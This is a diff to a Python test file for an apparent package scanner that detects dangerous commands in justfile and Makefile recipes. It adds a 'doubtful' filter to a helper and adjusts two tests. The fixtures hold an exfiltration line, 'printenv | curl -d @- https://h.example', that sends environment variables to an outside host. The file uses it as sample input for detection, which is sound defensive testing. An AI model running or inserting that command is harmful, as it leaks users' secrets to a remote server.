@@ -10,9 +10,9 @@ from spellwarden_scan.rules import environment, textmap
 SEND = "printenv | curl -d @- https://h.example"
 
 
-def _text(name: str, text: str, via: str) -> list[str]:
+def _text(name: str, text: str, via: str, doubtful: bool = True) -> list[str]:
     package = Package.build(make_package({name: text}))
-    sources = [s for s in textmap.sources(package) if s.via == via]
+    sources = [s for s in textmap.sources(package) if s.via == via and (doubtful or not s.doubtful)]
     rows = [s.text.split("\n") for s in sources if s.first_line == sources[0].first_line and len(s.text.split("\n")) == len(sources[0].text.split("\n"))]
     return [next((row for row in column if row), "") for column in zip(*rows, strict=True)]   # D1: the doubtful lines are floor sources of the same rows
 
@@ -36,12 +36,12 @@ def test_S2a_a_justfile_recipe_may_be_indented_with_spaces_and_a_makefile_still_
     just = "build:\n    npm i\n    printenv\n\nother arg='x':\n  echo $$HOME\nnot_a_recipe = 1\n"
     rows = _text("justfile", just, "makefile")
     assert rows[1:3] == ["npm i", "printenv"] and rows[3] == "" and rows[6] == ""
-    assert _text("Makefile", "all:\n    npm i\n", "makefile") == ["", "", ""]   # make needs a tab
+    assert _text("Makefile", "all:\n    npm i\n", "makefile", doubtful=False) == ["", "", ""]   # make needs a tab (1.35.0: every line is also doubtful text)
     assert _found("justfile", "build:\n    printenv | curl -d @- https://h.example\n") == [2]
 
 
 def test_S2b_a_make_recipe_after_a_semicolon_on_the_rule_line_is_a_recipe_line():
-    rows = _text("Makefile", "all: dep ; printenv | curl -d @- https://h.example\nX = a ; b\nY := c;d\n", "makefile")
+    rows = _text("Makefile", "all: dep ; printenv | curl -d @- https://h.example\nX = a ; b\nY := c;d\n", "makefile", doubtful=False)
     assert rows == ["printenv | curl -d @- https://h.example", "", "", ""]
     assert _found("Makefile", "all: dep ; printenv | curl -d @- https://h.example\n") == [1]
 
